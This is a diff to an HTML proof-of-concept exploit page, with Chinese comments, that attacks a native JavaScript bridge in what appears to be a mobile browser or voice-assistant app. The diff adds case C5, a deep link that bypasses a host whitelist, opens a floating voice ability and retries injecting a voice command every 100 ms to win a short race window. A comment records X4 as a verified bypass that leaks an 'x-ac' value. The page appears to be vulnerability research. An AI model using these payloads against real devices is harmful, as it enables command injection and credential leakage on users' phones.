@@ -42,6 +42,7 @@
 <a id="c2" href="#">C2 语音指令注入</a>
 <a id="c3" href="#">C3 合并（已知失败）</a>
 <a id="c4" href="#" class="key">C4 栈顶切换+悬浮窗+注入</a>
+<a id="c5" href="#" class="key">C5 轮询重试注入</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -124,7 +125,7 @@ var T = {
   v10: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)'
 };
 
-
+// X4 ✅已验证：两步序列绕过 :1528 的 isCurrentPage 短路 → x-ac 泄露
 T.x4 = 'javascript:'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
@@ -152,6 +153,27 @@ Object.keys(T).forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
+
+// C5 轮询重试：isFullActive() 窗口仅 ~147ms（onPageShow → onPageHide）
+// 每 100ms 重试一次 recognize 注入，共 31 次（3 秒），只要有一次落在窗口内即成功
+// 用 t==31 代替 t>30，避免 < > 字符干扰 H5 页面 url 参数解析
+var RETRY_JS = 'javascript:var t=0;var iv=setInterval(function(){t=t+1;'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&text=打开设置') + ',' + codes('recognize') + ');'
+  + 'if(t==31){clearInterval(iv)}},100)';
+
+T.c5 = 'javascript:'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating&parameters='
+          + JSON.stringify({ page: 'CustomWebPage', url: RETRY_JS }))
+  + ',' + codes('cct') + ')'
+  + '},1500)';
+
+var c5el = document.getElementById('c5');
+if (c5el) { c5el.href = dl(h5(T.c5)); }
 </script>
 
 </body>
